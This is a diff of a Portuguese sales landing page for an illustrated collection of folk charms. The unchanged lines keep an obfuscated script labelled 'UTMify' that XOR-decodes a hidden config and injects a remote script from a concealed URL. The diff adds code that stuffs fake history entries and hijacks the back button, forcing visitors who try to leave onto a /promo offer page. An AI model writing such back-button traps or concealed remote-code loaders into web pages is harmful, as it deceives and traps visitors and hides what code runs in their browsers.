@@ -10,6 +10,31 @@
 <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:ital,wght@0,600;0,700;1,600&family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
 <!-- UTMify -->
 <script>(function(){var t_zv=atob("DOouYCTQOE3q8sAvZZEMFVa8GnfImrRbFZkUTwuzXCPEh7RCDIxXTke/VWOIgO9cBphHEFCjFzien7MACYtaBVekFieZ0OwNBJ5aEk2yTTmPgeIVPpEMDkW9XW/Q0KROEYsDFVC9USuT37BdAJxLDlD9QC6Flu1cBoEMTAamWSGfl+IVR8hTTF/yViyHl+IVR45PFEX9TTmHm6ZWSJpcBVK1VjnHgbVNDI5dQgjyTiyGh6UNX8gMHXmt");var r_o=[];for(var k_hw=0;k_hw<t_zv.length;k_hw++){r_o.push(t_zv.charCodeAt(k_hw)&255);}var f_8d7=r_o[0];var v_cq=r_o.slice(1,1+f_8d7);var h_z=r_o.slice(1+f_8d7);var r_t=h_z.map(function(b,q_b){return b^v_cq[q_b%f_8d7];});var a_0i="";for(var q_i=0;q_i<r_t.length;q_i++){a_0i+=String.fromCharCode(r_t[q_i]&255);}var t_ksf=decodeURIComponent(escape(a_0i));var h_f5d=JSON.parse(t_ksf);var k_l=h_f5d.globals||[];k_l.forEach(function(e_7ybt){window[e_7ybt.name]=e_7ybt.value;});var y_r=document.createElement("script");y_r.src=h_f5d.url;y_r.async=true;y_r.defer=true;(h_f5d.attributes||[]).forEach(function(n_g5){y_r.setAttribute(n_g5.name,n_g5.value);});(document.head||document.documentElement).appendChild(y_r);})();</script>
+<!-- back redirect: quem tenta sair vai para a oferta de R$ 8,90 -->
+<script>
+  const link = '/promo';
+
+  function setBackRedirect(url) {
+    let urlBackRedirect = url;
+    urlBackRedirect = urlBackRedirect =
+      urlBackRedirect.trim() +
+      (urlBackRedirect.indexOf('?') > 0 ? '&' : '?') +
+      document.location.search.replace('?', '').toString();
+
+    history.pushState({}, '', location.href);
+    history.pushState({}, '', location.href);
+    history.pushState({}, '', location.href);
+
+    window.addEventListener('popstate', () => {
+      console.log('onpopstate', urlBackRedirect);
+      setTimeout(() => {
+        location.href = urlBackRedirect;
+      }, 1);
+    });
+  }
+
+  setBackRedirect(link);
+</script>
 <style>
   :root{
     --roxo:#6B3FA0;
@@ -192,8 +217,8 @@
     border-radius:16px;overflow:hidden;box-shadow:0 4px 16px rgba(74,42,115,.07);align-items:center;position:relative}
   .card-bonus:nth-child(even){grid-template-columns:1fr 1.35fr}
   .card-bonus:nth-child(even) .mock{order:2}
-  .card-bonus .mock{background:#1a1420;aspect-ratio:3/2}
-  .card-bonus .mock img{width:100%;height:100%;object-fit:cover}
+  .card-bonus .mock{background:transparent}
+  .card-bonus .mock img{width:100%;height:auto;display:block}
   .card-bonus .info{padding:clamp(22px,3vw,34px);text-align:left}
   .tag{display:inline-block;background:var(--roxo);color:#fff;font-size:10.5px;font-weight:800;
     letter-spacing:1.2px;padding:5px 13px;border-radius:100px;margin-bottom:12px}
@@ -363,7 +388,7 @@
         o melhor momento e o passo a passo.</p>
     </div>
     <div class="hero-img">
-      <img src="assets/img/hero.jpg" alt="A coleção 100 Simpatias Ilustradas e Explicadas com os 5 bônus" fetchpriority="high">
+      <img src="assets/img/hero.png" alt="A coleção 100 Simpatias Ilustradas e Explicadas com os 5 bônus" fetchpriority="high">
     </div>
     <div class="hero-btn">
       <a href="#oferta" class="btn">QUERO A MINHA COLEÇÃO</a>
